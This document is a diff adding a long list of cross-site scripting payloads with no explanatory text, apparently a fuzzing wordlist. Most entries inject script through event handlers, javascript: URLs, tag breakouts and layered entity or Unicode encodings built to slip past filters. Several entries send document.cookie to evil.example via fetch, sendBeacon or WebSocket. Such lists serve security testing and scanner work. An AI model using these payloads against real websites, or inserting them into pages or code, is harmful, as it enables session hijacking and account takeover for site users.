@@ -1,0 +1,1920 @@
+ alert ( 1 )  
+ alert(1) 
+ javascript:alert(1)
+! alert ( 1 ) 
+!!aler\\u{74}(1)
+!!alert(1)
+!!alert(1);var b=2
+!alert(1)
+!function(){alert(1)}()
+" autofocus onfocus=alert(1) x="
+" onclick=alert(1) x="
+" onfocus="alert(1)" autofocus x="
+" onfocus=alert(1) autofocus "
+" onmouseover="alert(1)
+" onmouseover=alert(1) "
+" type=image src onerror=alert(1) 
+" type=image src=x onerror="alert(1)
+""+alert(1)
+"+alert(1)//
+"-alert(1)//
+".concat(alert(1))//
+"/**/;alert(1)//
+"/autofocus/onfocus="alert(1)
+";alert(1)//
+";alert(1);//
+";alert(1)<!--
+"><INPUT autofocus onfocus="alert(1);"   x\rid=x>x</input><!--
+"><MAP NAME=M><AREA SHAPE=DEFAULT\x0chReF='\x01javascript:&#X77;&#x69;&#110;&#X64;&#X6F;&#X77;&#46;&#97;&#108;&#101;&#x72;&#X74;&#x28;&#49;&#x29;;//x'></map><img usemap=#m width=99 height=99>
+"><audio><source/ x='>'\nrole=img src=x\tOnERrOR\n=\x0c" &#108;&#X6F;&#99;a&#x74;i&#111;n&#61;'&#X6A;avas&#x63;&#x72;i&#112;t:&#97;ler&#X74;(1)';//x">x</<source><p>
+"><embed  role=img src=x\tonload='(ale&#114;t)(1)'\rclass=a>x//
+"><form x='>' action='\x01javascript:;onerror=alert;throw 1 '><button>x</button></form>//
+"><imG / data-x=1 srcset=x\tonerror =\x0c"prompt(1)" title='a b'\n>x<!--
+"><img src=x onerror=alert(1)>
+"><link\r\nrel=stylesheet href=x\nonerror="&Tab;window.alert&#40;1);//x" lang=en\n>x 
+"><script>alert(1)</script>
+"><svg><image/style=color:red\ronerror="i&#x6d;&#X70;ort&lpar;'data:text/javascr&#x69;pt,alert(1)')"\nx   xlink:href=x>x</<image>'
+"><svg><rect\ttitle='a b'   style=color:red\rwidth=99 height=99\tONCLICK ='1;window.alert(1);//x'>x//
+"><svg><set / / onbegin='&#X73;&#x65;&#x6c;&#102;&#91;&#39;&#X61;&#108;&apos;&#x2b;&#x27;&#X65;&#x72;&#X74;&#39;&rsqb;&#x28;&#x31;&#41;'\tattributeName=x to=1   role=img><!--
+"[alert(1)]//
+"\nalert(1)//
+"\nautofocus\nonfocus="alert(1)
+"autofocus onfocus=alert(1) x="
+"autofocus/onfocus="alert(1)
+"onclick="alert(1)"
+"onmouseover="alert(1)
+"type=image src onerror="alert(1)
+"};alert(1);//
+#!x\nalert(1)
+$=document;$.write('<img src=x onerror=alert(1)>')
+${[alert(1)]}
+${`${alert(1)}`}
+${alert(1),1}
+${alert(1)}
+' autofocus onfocus=alert(1) x='
+' onfocus='alert(1)' autofocus x='
+' onmouseover='alert(1)
+''+alert(1)
+''-alert(1)
+''.constructor.constructor('alert(1)')()
+''/**/-/**/alert/**/(/**/1/**/)
+''[alert(1)]
+'+alert(1)//
+'-alert(1)//
+'.concat(alert(1))//
+'/**/;alert(1)//
+'/><DETAilS lang=en\rlang=en\ropen ontoggle ='fetch(&#39;//evil.example/&#39;+document.cookie)'></details>
+'/><FoRM><ButtoN\nwidth=9 formaction\n="javascr&#105;pt:[1].map(alert)">x</button>'
+'/><INPUT x='>' onerror\t=\n"a=alert,a(1)"\x0csrc=1 type=image\x0cwidth=9>xx
+'/><cUSToM-taG tabindex=1 autofocus\ronfocus="&#10;setTimeout(alert)"\ttitle='a b' / ></custom-tag>
+'/><custom-tag/tabindex=1 autofocus\x0cstyle=color:red\nonfocus ="import('data:text/javascript,alert(1)')"></custom-tag> 
+'/><details open ontoggle ='\\u0061lert(1)'\ra=b=c >x</details>
+'/><emBeD\x0csrc=x onload ='\nalert(1)'\nclass=a>x
+'/><form><button / formaction= '&#1;javascript:[1].map(alert)'>x</button><p>
+'/><form><button/// formaction= "javascrip&NewLine;t:self['alert'](1)">x</button>
+'/><form><button\x0cformaction="javascr&#x69;pt:&NewLine;self['al'+'ert'](1);">x</button>x
+'/><iFrAMe\tsRc = '&#1;javascript:&#X5C;&#x75;&#48;&#x30;&#54;&#x31;le&#114;t(&#X31;)'>'
+'/><script>alert(1)</script>
+'/><script\nalt="x" src=/\nonerror\n=';[1].map(alert)'\na=b=c >x</script>//
+'/><svg><rect / width=99 height=99\x0coNclick=\n'/**/confirm(1)//'   id=x style=color:red />xx
+'/><textarea autofocus\nONfoCUS="&#70;&#x75;&#110;&#X63;&#X74;&#X69;&#111;&#110;&lpar;&#x27;&#x61;&#X6C;&#x65;&#x72;&#x74;&#40;&#x31;&rpar;&#x27;&rpar;&#x28;&#41;"\x0cwidth=9> 
+'/><viDEo\nsrc=x ONERROR=\n"&NewLine;x:alert(1);"\x0cdata-x=1\x0cwidth=9>x</video>x
+'/><video\x0ca=b=c\nonclick="window.alert(1)"\ncontrols alt="x" /></video>
+'1' . replace ( '1' , alert ) 
+'1'.replace('1',aler\\u{74})
+'1'.replace('1',alert)
+'1'.replace(/1/,\\u0061lert)
+'1'.replace(/1/,alert)
+'1'.replace(/1/,alert);var b=2
+'1'.replaceAll('1',alert)
+';alert(1)//
+';alert(1);//
+';alert(1)<!--
+'><BUTTON\x0cONCLICK="location='javascript:alert(1)'"\x0cstyle=color:red width=9>x//
+'><SELECT\ntitle='a b'\x0cautofocus\rOnFOcUs=[1].map(alert)>x
+'><audio><source\nsrc=x onerror='&#0000040;&#X61;&#x6c;&#X65;&#X72;&#x74;&#x29;&lpar;&#X31;&#41;'\x0cwidth=9   id=x>x
+'><button  autofocus\x0confocus\t=";self['al'+'ert'](1);"\n/>x</button><!--
+'><button\r\nautofocus\nonfocus\t="Function('alert(1)')()" />x</button>
+'><img src=x onerror=alert(1)>
+'><map name=m><area shape=default a=b=c hREF\n='javascript:alert`1`'></map><img usemap=#m width=99 height=99>
+'><object/data=x\ronErroR\n=\x0c"Function('alert(1)')()"\x0c/   id=x>x
+'><p OnfOcUS =\x0c';Function(&#39;alert(1)&#39;)();//x'\ncontenteditable autofocus\x0cx='>'\x0clang=en>x</p>
+'><p\r\nx='>'\rid=x\tonfOcuS =\x0c'x:top[`alert`](1)'\x0ccontenteditable autofocus>x</p>x
+'><script>alert(1)</script>
+'><svg><a/ XLINK:hRef\n="javascript:top[`alert`](1)"><text y=20>x</text></a>
+'><svg><animatemotion a=b=c onbegin\t=\x0c'self[&#39;alert&#39;](1)'\rclass=a\tdur=1s>x</<animatemotion><p>
+'><textarea autofocus oNfoCUS\n=\nalert.call(1,1)></textarea>
+'[alert(1)]//
+'\nalert(1)//
+'a'.replace(/./g,alert)
+'onclick='alert(1)'
+'use strict';aler\\u{74}(1)
+'use strict';alert(1)
+'x';alert(1)
+'};alert(1);//
+( ( ) => alert ( 1 ) ) ( ) 
+( ( ) => { alert ( 1 ) } ) ( ) 
+( window ) [ 'alert' ] ( 1 ) 
+( { a : alert } ) [ 'a' ] ( 1 ) 
+( { toJSON ( ) { alert ( 1 ) } } ) . toJSON ( ) 
+($=>\\u0061lert(1))()
+($=>alert(1))()
+(()=>alert(1))()
+(()=>alert(document.cookie))()
+(()=>alert)()(1)
+(()=>{({toString(){alert(1)}})+''})()
+(()=>{({x:alert(1)})})()
+(()=>{0?0:alert(1)})()
+(()=>{;;alert(1)})()
+(()=>{Function.prototype.constructor('alert(1)')()})()
+(()=>{Promise.reject(1).catch(alert)})()
+(()=>{[1,2].reduce(alert)})()
+(()=>{[1,2].sort(alert)})()
+(()=>{[]['constructor']['constructor']('alert(1)')()})()
+(()=>{[]['filter']['constructor']('alert(1)')()})()
+(()=>{[a]=[alert];a(1)})()
+(()=>{[window][0].alert(1)})()
+(()=>{alert (1)})()
+(()=>{alert(1)-1})()
+(()=>{alert(1)})()
+(()=>{alert(alert(1))})()
+(()=>{alert(document.domain)})()
+(()=>{alert.apply()})()
+(()=>{alert['call'](null,1)})()
+(()=>{eval('al'+'ert'+'(1)')})()
+(()=>{eval('alert\\x281\\x29')})()
+(()=>{eval(['ale','rt(1)'].join(''))})()
+(()=>{eval(decodeURIComponent('%61lert(1)'))})()
+(()=>{eval.apply(null,['alert(1)'])})()
+(()=>{eval.constructor('alert(1)')()})()
+(()=>{fetch('//evil.example/?'+document.cookie)})()
+(()=>{frames.alert(1)})()
+(()=>{function f(a=alert(1)){}f()})()
+(()=>{if(0);else alert(1)})()
+(()=>{isNaN.constructor`alert(1)```})()
+(()=>{navigator.sendBeacon('//evil.example',document.cookie)})()
+(()=>{new WebSocket('wss://evil.example/?'+document.cookie)})()
+(()=>{onerror=alert\nthrow 1})()
+(()=>{requestAnimationFrame(alert)})()
+(()=>{s=document.createElement('script');s.textContent='alert(1)';document.head.append(s)})()
+(()=>{self['al'+'ert'](1)})()
+(()=>{throw onerror=alert,1})()
+(()=>{top.window.alert(1)})()
+(()=>{void alert(1)})()
+(()=>{window.location='javascript:alert(1)'})()
+(()=>{window.self.alert(1)})()
+(()=>{window?.['alert'](1)})()
+(()=>{window['eval']('alert(1)')})()
+(()=>{}).\\u0063onstructor('alert(1)')()
+(()=>{}).constructor('alert(1)')()
+((\\u0061lert))(1)
+((a,b)=>a(b))(alert,1)
+((alert))(1)
+(/**/0/**/)/**/./**/constructor/**/./**/constructor/**/(/**/'alert(1)'/**/)/**/(/**/)
+(/**/function/**/*/**/(/**/)/**/{/**/alert/**/(/**/1/**/)/**/}/**/)/**/(/**/)/**/./**/next/**/(/**/)
+(/**/{/**/[/**/alert/**/(/**/1/**/)/**/]/**/:/**/1/**/}/**/)
+(0).constructor.constructor('alert(1)')()
+(0,alert)(1)
+(0,eval)('alert(1)')
+(0,eval)('alert(document.cookie)')
+(0||alert)(1)
+(1&&alert)(1)
+(1,alert)(1)
+(1,eval)('alert(1)')
+(1?alert:0)(1)
+(\\u0061lert)`1`
+(\\u0061lert,\\u0061lert)(1)
+(\nalert\n)\n`1`\n
+(\nfunction\n(\n)\n{\nreturn alert\n}\n)\n(\n)\n(\n1\n)\n
+(\nwindow\n)\n.\nalert\n(\n1\n)\n
+(\n{\na\n:\nalert\n}\n)\n[\n'a'\n]\n(\n1\n)\n
+(\n{\nvalueOf\n(\n)\n{\nalert\n(\n1\n)\n}\n}\n)\n+\n1\n
+(_=>alert(1))()
+(a=>a(1))(alert)
+(alert)((1))
+(alert)(1)
+(alert)`1`
+(alert,alert)(1)
+(async function(){alert(1)})()
+(async function(){alert(1)})();var b=2
+(async()=>alert(1))()
+(async()=>{}).\\u0063onstructor('alert(1)')()
+(async()=>{}).constructor('alert(1)')()
+(confirm,confirm)(1)
+(function(){!function(){alert(1)}()})()
+(function(){(0||alert)(1)})()
+(function(){+alert(1)})()
+(function(){1===alert(1)})()
+(function(){1^alert(1)})()
+(function(){Function('alert(1)')()})()
+(function(){Function(atob('YWxlcnQoMSk='))()})()
+(function(){[1].map(a=>alert(a))})()
+(function(){[].map.constructor('alert(1)')()})()
+(function(){[]['map']['constructor']`alert(1)```})()
+(function(){[alert].map(f=>f(1))})()
+(function(){\\u0065val(atob('YWxlcnQoMSk='))})()
+(function(){\xe2\x80\xa8alert(1)})()
+(function(){a=alert;a(1)})()
+(function(){a=alert;a?.(1)})()
+(function(){a\\u{6c}ert`1`})()
+(function(){alert(-1)})()
+(function(){alert(1)(2)})()
+(function(){alert(1)}())
+(function(){alert(1)})()
+(function(){alert.bind()(1)})()
+(function(){alert.call(null,1)})()
+(function(){alert\t(1)})()
+(function(){document.body.append(document.createRange().createContextualFragment('<img src=x onerror=alert(1)>'))})()
+(function(){eval("alert(1)")})()
+(function(){eval('ale'+'rt(1)')})()
+(function(){eval.constructor('alert(1)')()})()
+(function(){for(alert(1);0;);})()
+(function(){for(var i=0;i<1;i++)alert(i)})()
+(function(){if(alert(1));})()
+(function(){import("data:text/javascript,alert(1)")})()
+(function(){import('data:text/javascript,alert(1)')})()
+(function(){import('data:text/javascript;base64,YWxlcnQoMSk=')})()
+(function(){onerror=alert;x})()
+(function(){onerror=eval;throw'=alert\\x281\\x29'})()
+(function(){onunhandledrejection=()=>alert(1);Promise.reject()})()
+(function(){return alert})()(1)
+(function(){setTimeout(alert)})()
+(function(){setTimeout(function(){alert(1)},0)})()
+(function(){top[/al/.source+/ert/.source](1)})()
+(function(){try{throw onerror=alert}catch(e){e(1)}})()
+(function(){try{}finally{alert(1)}})()
+(function(){var x=alert(1)})()
+(function(){window ['alert'](1)})()
+(function(){window.Function('alert(1)')()})()
+(function(){window.self.alert(1)})()
+(function(){window['\\x61lert'](1)})()
+(function(){window['eval']('alert(1)')})()
+(function(){window['onerror']=alert;throw 1})()
+(function(){window['trela'.split('').reverse().join('')](1)})()
+(function(){window[['alert']](1)})()
+(function(){}).\\u0063onstructor('alert(1)')()
+(function(){}).constructor('alert(1)')()
+(function*(){alert(1)})().next()
+(null??alert)(1)
+(null??confirm)(1)
+(window).alert(1)
+(window).alert(1);var b=2
+(window)['alert'](1)
+(x=alert)(1)
+({[alert(1)]:1})
+({a:alert}).a(1)
+({a:alert})['a'](1)
+({alert:a}=window);a(1)
+({alert}).alert(1)
+({get x(){alert(1)}}).x
+({set x(a){alert(a)}}).x=1
+({toJSON(){alert(1)}}).toJSON()
+({toJSON(){confirm(1)}}).toJSON()
+({toString(){alert(1)}})+''
+({valueOf(){alert(1)}})+1
+({x:alert(1)})
+({}).constructor.constructor('alert(1)')()
++alert(1)
++alert(1);var b=2
++function(){alert(1)}()
+- -\\u0061lert(1)
+- -alert(1)
+--><b><INPUT/src=1 type=image OneRror="&lsqb;&#x31;&rsqb;&period;&#x6d;&#x61;&#X70;&lpar;&#X61;&#108;&#101;&#x72;&#116;&rpar; " title='a b'\x0cid=x >x
+--><b><LINK  rel=stylesheet href=x\x0conerror="prompt(1)"\nrole=img\talt="x" />x
+--><b><OBjEcT\tx='>' data=x onerror\n='\ndocument.body.innerHTML=&#39;<img src=y onerror=alert(1)>&#39; '   data-x=1 >x
+--><b><Svg><aNImAtemoTIon\r\ndur=1s   style=color:red\x0conbegin ='&lbrack;&#x31;&#93;&period;&#109;&#X61;&#112;&#40;&#X61;&#X6C;&#x65;&#114;&#X74;&rpar;' / >x</<animatemotion>x
+--><b><details/open='' ONTOGGLE='Function(&#39;alert(1)&#39;)()'\ra=b=c   data-x=1 /></details>'
+--><b><img\r\nsrc\ronerRor =\n'/**/&#X61;&#X6C;&#X65;&#x72;&#x74;&#0000040;&#100;&#X6F;&#99;&#117;&#x6d;&#x65;&#x6e;&#x74;&#46;&#x64;&#111;&#X6D;&#X61;&#x69;&#x6e;&#41;' title='a b'\n>x
+--><b><input\r\nonerror\t='&Tab;[1].ma&#112;(alert)//' title='a b'\nsrc=1 type=image>x</input>//
+--><b><label class=a\tonclick\n= " [1&rsqb;.map(aler&#116;);//x"\tx ><p>
+--><b><p/contenteditable autofocus onfocus="location='javascript:alert(1)'"   lang=en\ttitle='a b'>x</p><p>
+--><b><vidEo\tcontrols   onclick = '//\nlocation=&#39;javascript:alert(1)&#39;;'\nlang=en   lang=en ></video>//
+--><script>alert(1)</script>
+-alert(1)
+-function(){alert(1)}()
+/*\n*/alert(1)
+//\naler\\u{74}(1)
+//\nalert(1)
+//\nalert(1);var b=2
+//\ralert(1)
+0?0:alert(1)
+0||alert(1)
+1 in[alert(1)]
+1!=alert(1)
+1%alert(1)
+1&&alert(1)
+1&alert(1)
+1**\\u0061lert(1)
+1**alert(1)
+1*alert(1)
+1+alert(1)
+1,alert(1)
+1-alert(1)
+1-alert(document.cookie)
+1-confirm(1)
+1/**/%/**/alert/**/(/**/1/**/)
+1/**/+/**/alert/**/(/**/1/**/)
+1/**/-/**/alert/**/(/**/1/**/)
+1/**/===/**/alert/**/(/**/1/**/)
+1/**/>>>/**/alert/**/(/**/1/**/)
+1/alert(1)
+1;<A/ href=#\noNclicK ="x:alert`1`;"\rx>x<p>
+1;<CustOM-tag\x0ctabindex=1 autofocus\rONFOCUS='top&#91;`a&#X6C;&#X65;rt`]&#40;&#x31;)'\x0ctitle='a b' lang=en>xx
+1;<button/onclick= "x:document.body.innerHTML='<img src=y onerror=alert(1)>'" id=x\nclass=a>x
+1;<foRM><BUttoN a=b=c formaction\n=java&#x0d;script:&#X76;&#x6f;&#105;&#X64;&#x20;&#97;&#108;&#x65;&#114;&#X74;&#x28;1&#41;>x</button>x
+1;<form><button class=a formaction\n=jav&#97;script:&#10;&#X77;&#x69;&#110;do&#X77;.&#X61;l&#101;&#x72;t(&#x31;)>x</button>
+1;<iframe\nlang=en src= "\x1fjavascript:document.body.innerHTML='<img src=y onerror=alert(1)>'">x
+1;<input/type=image src=x\ralt="x"   data-x=1\tonerror="self['alert'](1)"\n>x</input>
+1;<svg><animate/attributeName=x dur=1s\ronbegin=\x0c'&NewLine;&#X73;&#X65;&#x6c;&#102;&lbrack;&apos;&#97;&#x6c;&#39;&#43;&#39;&#X65;&#x72;&#116;&#x27;&rsqb;&#40;&#X31;&#41;;//x'   title='a b'\rwidth=9\n>
+1;<svg><animatetransform attributeName=transform   onbegin ='&#x5c;&#x75;&#48;&#x30;&#x36;&#X31;&#x6c;&#X65;&#X72;&#x74;&#0000040;&#X31;&#41;'\ttitle='a b' data-x=1 >xx
+1;<textarea ONFOCUS="&#x76;&#X6F;&#X69;&#x64;&#X20;&#x61;&#108;&#x65;&#114;&#116;&#0000040;&#x31;&rpar;"\x0cautofocus   x >x
+1;alert(1)
+1<<alert(1)
+1<\\u0061lert(1)
+1<alert(1)
+1===alert(1)
+1==alert(1)
+1>>>alert(1)
+1>>>alert(document.cookie)
+1>>alert(1)
+1>alert(1)
+1?alert(1):0
+1\n&&\nalert\n(\n1\n)\n
+1\n*\nalert\n(\n1\n)\n
+1\n<<\nalert\n(\n1\n)\n
+1\n?\nalert\n(\n1\n)\n:\n0\n
+1^alert(1)
+1^alert(1);var b=2
+1|aler\\u{74}(1)
+1|alert(1)
+1|prompt(1)
+;;alert(1)
+<!-- --!><script>alert(1)</script>
+<!-- x --><MAP NAME=M><AREA SHAPE=DEFAULT alt="x" href='javasc\tript:top[`alert`](1)'></map><img usemap=#m width=99 height=99><!--
+<!-- x --><TABLE><TD  onclick\t='self[&#39;al&#39;+&#39;ert&#39;](1)'\rx='>' id=x\n>x</<td> 
+<!-- x --><a/ style=color:red HREf= "javasc\nript:window&period;al&#x65;rt&#x28;1) ">x</a>//
+<!-- x --><b\nonmouseup\n=\x0c&lpar;&#X61;&#X6C;&#x65;&#X72;&#X74;&#x29;&#x28;&#X31;&rpar; x\x0cclass=a >x</b>//
+<!-- x --><detAIlS id=x ontoggle="&#100;&#x6f;cu&#x6d;e&#x6e;t&period;b&#111;dy.&#x69;&#X6E;&#X6E;&#x65;rH&#X54;ML&equals;&#39;<&#X69;&#X6D;g&#32;&#115;rc=&#X79; &#x6f;&#110;&#x65;rro&#x72;&equals;ale&#x72;&#116;(1&#41;>'"\topen='' data-x=1>x<!--
+<!-- x --><image/style=color:red onerror\n= "location='javascript:alert(1)'"\rsrc=y>x</image><p>
+<!-- x --><input data-x=1\tonerror=\n"\ntop[`alert`](1)"\ntype=image src=x data-x=1 /></input><!--
+<!-- x --><mARquee\x0calt="x"   ONCLICK\n="alert(document&#46;doma&#105;n)"><p>
+<!-- x --><svG><A\r\nx='>' hREF= '&#X6A;&#X61;&#118;&#97;&#115;&#X63;&#X72;&#105;&#112;&#116;&colon;&Tab;self[&#39;al&#39;+&#39;ert&#39;](1) '><text y=20>x</text></a>
+<!-- x --><svg/ width=1 onload = 'window.alert(1)'\x0ctitle='a b'></svg>'
+<!-- x --><svg><svg / onload="&Tab;&#X46;&#X75;&#X6E;&#99;&#X74;&#105;&#111;&#110;&#0000040;&#39;&#x61;&#X6C;&#101;&#X72;&#116;&#x28;&#49;&#41;&apos;&#x29;&#x28;&rpar;;//x"\r/\n>x</<svg>x
+<!---><script>alert(1)</script>
+<!--><script>alert(1)</script>
+<!--\n\\u0061lert(1)
+<!--\nalert(1)
+<!--\nconfirm(1)
+<![CDATA[><script>alert(1)</script>
+<!x><script>alert(1)</script>
+</p><A lang=en href="&#106;&#97;&#118;&#X61;&#115;&#99;&#114;&#X69;&#x70;&#x74;&#58;alert.call(1,1)">x</a>//
+</p><SeLecT autofocus onfocus=\n"co&#x6e;firm(1)"\nx\rrole=img\n></select><p>
+</p><body onload= "javascript:eval('alert(1)') "\x0cwidth=9 >x</body>'
+</p><details/ONCLICK = "[1].map(alert)"\x0cx></details>//
+</p><h1\r\ntabindex=0 autofocus onfocus ="alert.call(1,1);//x"\x0cwidth=9>xx
+</p><image\nsrc=x\x0cONERROR\t=\x0cjavascript:alert.call(1,1);//x width=9>x</image><p>
+</p><maRqUEE\r\nONCLICK ="fetch('//evil.example/'+document.cookie)"\rlang=en a=b=c></marquee>x
+</p><object\x0conerror = "&Tab;eval('alert(1)')"\x0cdata-x=1 data-x=1 data=x /> 
+</p><sTYlE / oNLOAD=\x0c'//\ntop[`alert`](1)'\x0clang=en data-x=1 />x</style>
+</p><sVG><aNImatEmotiON dur=1s   onbegin='confirm(1)' width=9\tlang=en></<animatemotion>
+</p><svg><aNIMaTe attributeName=x dur=1s\tonbegin="fetch('//evil.example/'+document.cookie)" lang=en\x0cx></<animate>'
+</p><svg><animate attributeName=x dur=1s\x0conbegin="alert.call(1,1) "\nstyle=color:red\nwidth=9>//
+</p><svg><animatetransform\nattributeName=transform\tstyle=color:red\x0cclass=a onbegin= "alert`1`"></<animatetransform>//
+</p><video/ controls   onclick =\x0c'import(&#39;data:text/javascript,alert(1)&#39;)' style=color:red\nclass=a />x</video>//
+</p><x\x0conclick = "javascript:alert?.(1);//x" class=a\nstyle=color:red>x'
+</script><img src=x onerror=alert(1)>
+</script><script>alert(1)</script>
+</script><svg onload=alert(1)>
+</style><script>alert(1)</script>
+</textarea><BUttoN\r\ntitle='a b'\tautofocus ONfOCuS =\n"javascript:Function('&#97;lert(1)')&lpar;)//"\n>x//
+</textarea><MAP nAmE=M><Area Shape=defAULt\r\nhref="javascript:document.body.innerHTML='<img src=y onerror=alert(1)>'"></map><img usemap=#m width=99 height=99><p>
+</textarea><a\nx='>'\n/\rhref=x autofocus\tonfocus\t={alert(1)}>x</a>'
+</textarea><a\r\nhref=#   onclick="\nself['alert'](1)"\rrole=img width=9>x
+</textarea><body / a=b=c\x0conpageshow\n=alert.call(1,1)   title='a b'>x</body>x
+</textarea><custom-tag//tabindex=1 autofocus\toNfocus=\n'window.alert(1)'\x0ctitle='a b'\r/ >x</custom-tag>//
+</textarea><iFRAMe/role=img SrC\n="javascript:self['alert'](1)">
+</textarea><img\tsrcset=x   ONERROR\t=\n"confirm(1)"   alt="x" /></img>
+</textarea><script>alert(1)</script>
+</textarea><svg><aNIMaTetrANsfORM\nattributeName=transform\tonbegin ="window.alert(1)"\x0cx>x<!--
+</textarea><svg><svg  width=9   width=9\rONLOAD=\n'&#x61;&#x6c;&#101;&#x72;&#x74;&#40;&#x64;&#111;&#X63;&#x75;&#x6d;&#X65;&#X6E;&#X74;&period;&#x64;&#x6f;&#x6d;&#x61;&#105;&#x6e;&#x29;;'\n>x
+</textarea><x\r\nonmouseover\n=\x0calert(document.domain) >x</x><p>
+</title><IMG//src=/\toNERroR =&#x73;e&#X74;T&#X69;meout(alert)\tx x='>'> 
+</title><audio onerror=\\u006&#x31;ler&#116;(1) src\ra=b=c\x0cstyle=color:red>
+</title><audio\x0csrc=x   onerror\t=\x0c[1].map(alert) x   role=img></audio><p>
+</title><button id=x\talt="x" ONFOCUS=\x0c' window.alert(1)'\x0cautofocus\n>x</button>
+</title><button\tONCLICK\n=\x0c'alert?.(1)' lang=en   role=img>x'
+</title><form><button id=x formaction= "&#106;&#X61;&#118;&#97;&#115;&#X63;&#x72;&#105;&#x70;&#x74;&colon;&#X6F;&#110;error=&#97;l&#X65;&#X72;t;t&#x68;&#x72;&#X6F;&#x77; &#X31;">x</button>
+</title><form\r\nstyle=color:red action = 'javascript:x:alert.call(1,1)'><button>x</button></form>
+</title><iframe\r\nstyle=color:red srcdoc=x   onload\t= '&Tab;sel&#x66;[&#39;&#x61;lert&#39;&rsqb;(1&#x29; ' style=color:red></iframe>
+</title><image src=y   oNerRoR\t=\n'prompt(1)'\x0calt="x" class=a>x
+</title><image/ src=y\x0conerror ='import(&#39;data:text/javascript,alert(1)&#39;)'\x0calt="x"\n>x//
+</title><label\x0conclick=\x0c'[1].map(alert)'\x0crole=img\talt="x">x</label><!--
+</title><object lang=en data=x\ronerror="x:Function('alert(1)')()"\nalt="x">x</object>
+</title><script>alert(1)</script>
+</title><script\x0conerror =\n'document.body.innerHTML=&#39;<img src=y onerror=alert(1)>&#39;'   style=color:red\rsrc=x class=a ></script><!--
+</title><svg><image//xlink:href=x onerror= '&NewLine;eval(&#39;alert(1)&#39;)' role=img role=img></<image>
+</title><svg\r\ndata-x=1 ONLOAD\n="{alert(1)}"\x0cxmlns=http://www.w3.org/2000/svg>x</svg>//
+</title><x\toNmouSEOVeR\n='confirm&#x28;1)'\x0cstyle=color:red data-x=1>x<p>
+</x><script>alert(1)</script>
+<<script>alert(1)//<</script>
+<?x><script>alert(1)</script>
+<A//tabindex=0 autofocus   data-x=1\ronfocus=\x0c'&lcub;&#x61;&#X6C;&#101;&#114;&#x74;&lpar;&#49;&rpar;&#125;'>x</a>
+<AuDIo/src=x OnloaDstARt='alert(document.domain)'\rtitle='a b' >x
+<BODY\tonload\t=prompt(1)> 
+<IFRAME ONLOAD=alert(1)>
+<IMG SRC=x ONERROR=alert(1)>
+<INpUT/ type=image src=x onerror =\n'\n(alert)(1);//x'   style=color:red\n>x
+<LInK oNerROr="self['alert'](1)"   id=x\rrole=img\x0crel=stylesheet href=x>x//
+<MARQUEE/ onclick\t=\x0calert(1)></marquee>x
+<SCRIPT>alert(1)</SCRIPT>
+<SCRIpt src=/\rOnerRor ='document.body.innerHTML=&#39;<img src=y onerror=alert(1)>&#39;'\nrole=img\x0cdata-x=1 >x</script>'
+<SCriPt src=x\x0c/\noNerroR=\x0c'//\nalert?.(1);'>x</script>
+<SVG><IMAGE\thref=x\nonerror= " alert(document.domain);"   style=color:red\rtitle='a b' >x</<image>//
+<SVg><RecT\twidth=99 height=99\x0conclick\t="window.alert(1)"   class=a\nid=x>xx
+<ScRiPt>alert(1)</sCrIpT>
+<SelECt\trole=img OnFOcuS=\x0c';a=alert,a(1);'\x0c/\x0cautofocus>x</select>//
+<StylE onload\t="x:alert(1)"   data-x=1>x</style>
+<SvG  viewBox='0 0 1 1'\x0conload\n=\n"eval('alert(1)')"   width=9\rdata-x=1 />x</svg>
+<SvG><animATe/attributeName=x dur=1s onbegin='alert(1)'\x0cx='>'\n>x</<animate>'
+<TExtArEA//x\x0confocus=\n"a=alert,a(1)"   autofocus></textarea><!--
+<Video / controls\nonclick='&NewLine;c&#X6F;nf&#X69;&#X72;m&#40;&#x31;&#x29; '\x0crole=img\tdata-x=1 /></video><!--
+<a  style=color:red HreF="ja\tvascript:a&#108;ert&#40;document.domain)">x</a>
+<a href="javascript:alert(1)">x</a>
+<a href=' javascript:alert(1)'>x</a>
+<a href='&#106;avascript:alert(1)'>x</a>
+<a href='&#1;javascript:alert(1)'>x</a>
+<a href='&#x6a;avascript:alert(1)'>x</a>
+<a href='\njavascript:alert(1)'>x</a>
+<a href='\x01javascript:alert(1)'>x</a>
+<a href='j&#97;vascript:alert(1)'>x</a>
+<a href='java&#10;script:alert(1)'>x</a>
+<a href='java&NewLine;script:alert(1)'>x</a>
+<a href='java&Tab;script:alert(1)'>x</a>
+<a href='java\nscript:alert(1)'>x</a>
+<a href='java\rscript:alert(1)'>x</a>
+<a href='java\tscript:alert(1)'>x</a>
+<a href='javascript&#58;alert(1)'>x</a>
+<a href='javascript&#x3a;alert(1)'>x</a>
+<a href='javascript&colon;alert(1)'>x</a>
+<a href='javascript:"<b>";alert(1)'>x</a>
+<a href='javascript:/**/alert(1)'>x</a>
+<a href='javascript:\nalert(1)'>x</a>
+<a href='javascript:alert(1)'>x</a>
+<a href='javascript:void(alert(1))'>x</a>
+<a href='javascript\n:alert(1)'>x</a>
+<a href=JaVaScRiPt:alert(1)>x</a>
+<a href=javascript:alert(1)>x</a>
+<a href=x autofocus onfocus=alert(1)>x</a>
+<a onclick=alert(1)>x</a>
+<a tabindex=0 autofocus onfocus=alert(1)>x</a>
+<a target=_self href=javascript:alert(1)>x</a>
+<a x=y href=javascript:alert(1)>x</a>
+<a/href="java&Tab;script: a&#61;&#x61;&#X6C;&#x65;r&#116;,a(1&rpar;//">x</a>x
+<a/href=javascript:alert(1)>x</a>
+<aUdio><Source / src=x\nonerror =\x0c"confirm(1)"\talt="x"\ra=b=c\n>x</<source>
+<a\nhref=# width=9\rrole=img\roNMOUsEovER ='\\u0061&#108;ert(1&#41;' />x</a>x
+<audio onloadstart=alert(1) src=x>
+<audio src onerror=alert(1)>
+<audio src='data:audio/wav;base64,UklGRigAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQQAAAAAAA==' oncanplay=alert(1)>
+<audio src='data:audio/wav;base64,UklGRigAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQQAAAAAAA==' oncanplaythrough=alert(1)>
+<audio src='data:audio/wav;base64,UklGRigAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQQAAAAAAA==' ondurationchange=alert(1)>
+<audio src='data:audio/wav;base64,UklGRigAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQQAAAAAAA==' onloadeddata=alert(1)>
+<audio src='data:audio/wav;base64,UklGRigAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQQAAAAAAA==' onloadedmetadata=alert(1)>
